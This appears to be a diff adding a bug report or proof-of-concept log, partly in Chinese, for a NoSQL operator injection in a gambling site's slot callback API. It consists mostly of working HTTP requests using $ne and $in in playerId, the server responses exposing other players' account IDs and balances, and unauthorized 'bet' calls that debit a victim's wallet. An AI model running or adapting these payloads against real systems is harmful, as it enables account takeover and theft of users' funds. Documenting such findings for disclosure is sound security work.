@@ -1,0 +1,49 @@
+POST /api/slot/callback HTTP/1.1
+Host: growi.gg
+Content-Type: application/json
+
+{"command":"authenticate","playerId":{"$ne":null},"sessionId":"x","currency":"DLS"}
+
+--- 实测回显 1：操作符命中任意玩家（未鉴权） ---
+HTTP/1.1 200 OK
+{"result":0,"status":"OK","data":{"account":"69053055e83aafe4f6f4c4cb","balance":57.15}}
+
+--- 判据 2：$in 精确指定受害者 ---
+POST /api/slot/callback HTTP/1.1
+Host: growi.gg
+Content-Type: application/json
+
+{"command":"authenticate","playerId":{"$in":["692b900746b61f325e864250"]},"sessionId":"x","currency":"DLS"}
+
+HTTP/1.1 200 OK
+{"result":0,"data":{"account":"692b900746b61f325e864250","balance":6643.07}}
+
+--- 判据 3（核心）：bet 对命中钱包真实扣款 ---
+POST /api/slot/callback HTTP/1.1
+Host: growi.gg
+Content-Type: application/json
+
+{"command":"bet","playerId":{"$ne":null},"sessionId":"x","currency":"DLS","amount":10,"transactionId":"nb-10"}
+
+HTTP/1.1 200 OK
+{"result":0,"data":{"balance":46.04},"balance":46.04}
+
+--- 扣款序列（同一钱包 69053055e83aafe4f6f4c4cb）---
+初始              57.15
+bet 0.01  ->      57.14
+bet 0.1   ->      57.04
+bet 1     ->      56.04
+bet 10    ->      46.04
+合计扣减 11.11 = 57.15 - 46.04（精确吻合）
+bet 0.001 ->      余额不变（低于最小单位）
+
+--- 类型/操作符对照（负控） ---
+{"command":"authenticate","playerId":{"$regex":"^692b"},...}  -> HTTP 500（ObjectId cast 失败）
+{"command":"authenticate","playerId":{"$where":"..."},...}   -> HTTP 500
+{"command":"authenticate","playerId":{"$gt":""},...}         -> HTTP 500
+说明：playerId 确实进入 Mongoose 查询构造；$ne / $in 这类能被 cast 成 ObjectId 语义的操作符会被求值。
+
+--- 未打通部分（如实记录） ---
+win 命令未观测到可用入账：需要有效 pending 交易，本次未构造成功。
+slot 钱包与站点可提现 balance 为两个账本，本条记的是「未授权扣减他人 slot 余额」，
+不等于已把资金提现到自有账户。
